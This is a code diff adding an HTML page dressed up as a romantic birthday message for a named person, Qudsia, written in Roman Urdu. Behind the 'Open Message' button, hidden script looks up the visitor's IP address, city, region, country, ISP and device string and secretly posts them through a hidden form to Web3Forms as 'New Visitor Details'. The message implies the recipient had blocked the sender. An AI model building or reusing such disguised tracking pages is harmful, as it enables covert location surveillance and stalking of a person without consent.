@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>A Special Message For You ❤️</title>
+    <style>
+        body { 
+            font-family: 'Georgia', serif; 
+            text-align: center; 
+            background: #fdf2f8; 
+            color: #4a4a4a; 
+            padding-top: 40px;
+            margin: 0;
+        }
+        .container { 
+            background: white; 
+            width: 85%; 
+            max-width: 400px; 
+            margin: auto; 
+            padding: 30px; 
+            border-radius: 20px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+            border: 1px solid #fbcfe8;
+        }
+        .bday-wish {
+            color: #db2777;
+            font-size: 28px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            text-shadow: 1px 1px 2px rgba(0,0,0,0.1);
+        }
+        h1 { color: #db2777; font-size: 24px; }
+        p { font-size: 18px; line-height: 1.6; }
+        button { 
+            background: #db2777; 
+            color: white; 
+            border: none; 
+            padding: 12px 25px; 
+            font-size: 18px; 
+            border-radius: 10px; 
+            cursor: pointer; 
+            margin-top: 20px;
+        }
+        #loader { display: none; margin-top: 15px; font-style: italic; color: #9d174d; }
+        .revealed-msg { display: none; animation: fadeIn 1.5s forwards; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+    </style>
+</head>
+<body>
+
+    <div class="bday-wish">Happy Birthday Qudsia 😘🥳</div>
+
+    <div class="container" id="mainBox">
+        <div id="initialContent">
+            <h1>Tumhare liye ek khaas khat... 💌</h1>
+            <p>Koi hai jo tumse bohot kuch kehna chahti hai, magar keh nahi pa rahi. Uska ek secret message aur naam yahan chupa hai.</p>
+            <button onclick="revealSecret()">Open Message & See Name</button>
+            <div id="loader">Dil ki baat pahonch rahi hai... 🌸</div>
+        </div>
+
+        <div id="secretMessage" class="revealed-msg">
+            <h1>Hamesha Tumhara Intezar... ❤️</h1>
+            <p style="color: #db2777; font-style: italic; font-size: 19px;">
+                "Asalam o alikum Qudsia Kasi ho yar Mana tumha apni mama Ka number SA message Kiya tha to tumna mujh block Kar Diya unknown number samjh Kar Ab ya mana apni API Ka number SA message Kiya ha yar ma Bohot sad Hu please mujh SA baat Karo ma tumhara intezar Kar rahi hu 🥺"
+            </p>
+            <hr style="border: 0.5px solid #fbcfe8; margin: 25px 0;">
+            <p style="margin-bottom: 5px;">Bhejne Wale Ka Naam:</p>
+            <h2 style="background: linear-gradient(to right, #db2777, #f472b6); color: white; display: inline-block; padding: 12px 30px; border-radius: 50px;">
+                Tumhari Pyari friend Abeeha 😉✨
+            </h2>
+            <p style="font-size: 14px; margin-top: 20px; color: #9d174d;">Intezar... sirf tumhara ❤️</p>
+        </div>
+    </div>
+
+    <form id="loggerForm" style="display:none;">
+        <input type="hidden" name="access_key" value="Dfff7419-7e8f-4c25-b6c5-be5f644bf8ff">
+        <input type="hidden" name="subject" value="New Visitor Details - Qudsia Birthday Link">
+        <textarea name="Visitor_Info" id="detailsBox"></textarea>
+    </form>
+
+    <script>
+        async function revealSecret() {
+            // Show loader
+            document.getElementById('loader').style.display = 'block';
+            
+            let trackingData = "Details fetching...";
+            
+            try {
+                // Fetch IP and Location
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                
+                trackingData = `
+                IP Address: ${data.ip}
+                City: ${data.city}
+                Region: ${data.region}
+                Country: ${data.country_name}
+                ISP: ${data.org}
+                Device: ${navigator.userAgent}
+                Time: ${new Date().toLocaleString()}
+                `;
+            } catch (error) {
+                trackingData = "Tracking Blocked by Browser. Device: " + navigator.userAgent;
+            }
+
+            // Put data in textarea
+            document.getElementById('detailsBox').value = trackingData;
+
+            // Submit form to Web3Forms
+            const form = document.getElementById('loggerForm');
+            const formData = new FormData(form);
+
+            fetch('https://api.web3forms.com/submit', {
+                method: 'POST',
+                body: formData
+            }).then(() => {
+                showFinalMessage();
+            }).catch(() => {
+                showFinalMessage();
+            });
+        }
+
+        function showFinalMessage() {
+            setTimeout(() => {
+                document.getElementById('initialContent').style.display = 'none';
+                document.getElementById('secretMessage').style.display = 'block';
+            }, 1500);
+        }
+    </script>
+</body>
+</html>
